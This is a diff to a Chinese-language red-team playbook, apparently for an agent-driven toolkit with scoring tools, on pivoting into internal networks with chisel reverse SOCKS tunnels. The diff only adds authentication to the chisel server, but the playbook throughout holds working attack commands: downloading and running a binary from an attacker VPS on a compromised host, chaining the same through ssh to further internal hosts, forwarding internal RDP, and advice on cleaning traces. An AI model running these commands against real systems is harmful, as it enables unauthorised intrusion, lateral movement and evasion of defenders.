@@ -43,15 +43,15 @@ enabled: true
 ```bash
 # 1) 我方 VPS 起服务端（tmux 里跑，别让 SSH 断开杀掉）
 tmux new -s chisel
-$DSH_HOME/redteam/toolkit/chisel/chisel server -p 9443 --reverse --socks5
+$DSH_HOME/redteam/toolkit/chisel/chisel server -p 9443 --reverse --socks5 --auth "$CHISEL_USER:$CHISEL_PASS"
 #    --reverse  允许客户端注册反向隧道
 #    --socks5   开启内置 SOCKS5（客户端连上后该端口即可用）
-#    可选加固：--auth user:pass   加认证，避免被扫到白用
+#    --auth     必填：公网 VPS 端口会被扫，禁止裸跑
 #    可选伪装：--backend http://127.0.0.1:80  把 Web 流量转发到本地站点
 
 # 2) 目标侧起客户端（通过已有的 RCE/命令执行点跑；先把二进制拉上去）
 curl -s http://$REDTEAM_VPS_HOST:9100/chisel -o /tmp/c && chmod +x /tmp/c
-/tmp/c client $REDTEAM_VPS_HOST:9443 R:socks
+/tmp/c client $REDTEAM_VPS_HOST:9443 --auth "$CHISEL_USER:$CHISEL_PASS" R:socks
 #    R:socks = 反向 SOCKS；连上后 VPS 的 1080 端口即为内网 SOCKS5 入口
 
 # 3) 本机通过 VPS 的 SOCKS 访问内网
@@ -64,7 +64,7 @@ proxychains4 -f runs/proxychains-1080.conf curl -s http://10.0.0.5/
 
 ```bash
 # 目标侧：把内网 10.0.0.5:3389 映射到 VPS 的 13389
-/tmp/c client $REDTEAM_VPS_HOST:9443 R:13389:10.0.0.5:3389
+/tmp/c client $REDTEAM_VPS_HOST:9443 --auth "$CHISEL_USER:$CHISEL_PASS" R:13389:10.0.0.5:3389
 # 本机：直接连 VPS:13389 即为内网 3389
 rdesktop $REDTEAM_VPS_HOST:13389
 ```
@@ -84,14 +84,14 @@ chisel client <target>:9443 1080:socks
 ```bash
 # 已有 A 隧道（suo5 → 127.0.0.1:1080），要通过 A 在内网主机 B 上再起 chisel
 proxychains4 -f runs/proxychains-1080.conf \
-  ssh user@10.0.0.6 "curl -s http://$REDTEAM_VPS_HOST:9100/chisel -o /tmp/c && chmod +x /tmp/c && nohup /tmp/c client $REDTEAM_VPS_HOST:9443 R:socks2 &"
+  ssh user@10.0.0.6 "curl -s http://$REDTEAM_VPS_HOST:9100/chisel -o /tmp/c && chmod +x /tmp/c && nohup /tmp/c client $REDTEAM_VPS_HOST:9443 --auth "$CHISEL_USER:$CHISEL_PASS" R:socks2 &"
 # 逐层扩大可达范围，每层都要登记隧道与可达网段
 ```
 
 ## 五、纪律与自保
 
 1. **必须跑在 tmux / nohup 里**：会话断开隧道就没了（`nohup ... &` 或 `tmux`）。
-2. **服务端加认证**：公网 VPS 上的 chisel 服务端会被扫端口，加 `--auth user:pass`，用完 `pkill` 关掉。
+2. **服务端必须加认证**：公网 VPS 上的 chisel 服务端会被扫端口，`--auth user:pass` 必填；每次生成随机口令，先 `redteam_credential_add`，命令用变量，用完 `pkill` 关掉。
 3. **端口选择**：别用 80/443（可能被 VPS 上别的服务占用），用 9443/8443 等高位端口；
    **VPS 安全组要放行**。
 4. **目标侧落地要清理痕迹与文件**：`/tmp/c` 用完可删；注意别把二进制放在有明显特征的路径。
@@ -107,7 +107,9 @@ proxychains4 -f runs/proxychains-1080.conf \
    - `entry_kind`：**必须是 `target-outbound`**（目标反弹/目标上跑 chisel 客户端）或
      `target-http`（经目标 WebShell）、`target-agent`（经目标已控进程）；
      ⛔ 只在自己 VPS 上开代理填 `self-only`——**会被标"不算突破"**；
-   - `command`：完整命令原文（服务端 + 客户端两段都要）。
+   - `auth_mode`：`basic`（必填，不能用 none）；
+   - `auth_ref`：`redteam_credential_add` 返回的凭据 ID；
+   - `command`：服务端 + 客户端两段命令，口令用变量/脱敏。
 2. **实测连通性**：`curl --socks5-hostname <listen> http://<内网目标>/` 或 `proxychains4 -f ... curl ...`，
    通了才算隧道成立；然后 `redteam_session_check` 回写状态。
 3. **得分**：隧道可达内网 → `redteam_score_hit`（`boundary`，evidence 写「隧道地址｜可达网段｜实测访问到的内网目标」）；
